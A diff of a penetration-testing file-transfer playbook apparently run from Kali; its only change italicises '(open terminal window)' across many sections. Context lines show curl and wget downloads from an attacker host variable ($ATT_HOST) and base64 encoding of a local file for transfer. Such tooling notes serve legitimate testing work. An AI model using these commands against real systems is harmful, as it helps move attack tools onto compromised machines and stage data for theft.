@@ -26,7 +26,7 @@ TESTED ON: Kali 2023.2
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -67,7 +67,7 @@ TESTED ON: Kali 2023.2
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -100,7 +100,7 @@ curl http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE -o $PWD/$RFILE; md5sum $PWD/$RFIL
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -129,7 +129,7 @@ TESTED ON: Kali 2023.2
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -168,7 +168,7 @@ TESTED ON: Kali 2023.2
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -215,7 +215,7 @@ TESTED ON: Kali 2023.2
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -255,7 +255,7 @@ tmp_dl_file=$(find /tmp -type f -name "$RFILE" 2>/dev/null | grep '/tmp/tmp\.' |
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -291,7 +291,7 @@ TESTED ON: Kali 2023.2
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -330,7 +330,7 @@ TESTED ON: Kali 2023.2
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -391,7 +391,7 @@ cat $LFILE | base64 -w0 > ${LFILE}.b64;
 
 **2. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **3. [CLIENT] specify file transfer parameters**
 
@@ -440,7 +440,7 @@ TESTED ON: Kali 2023.2
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
@@ -473,7 +473,7 @@ wget http://$ATT_HOST:$ATT_PORT$ATT_PATH$RFILE -O $PWD/$RFILE; md5sum $PWD/$RFIL
 
 **1. [CLIENT] open terminal session**
 
-(open terminal window)
+*(open terminal window)*
 
 **2. [CLIENT] specify file transfer parameters**
 
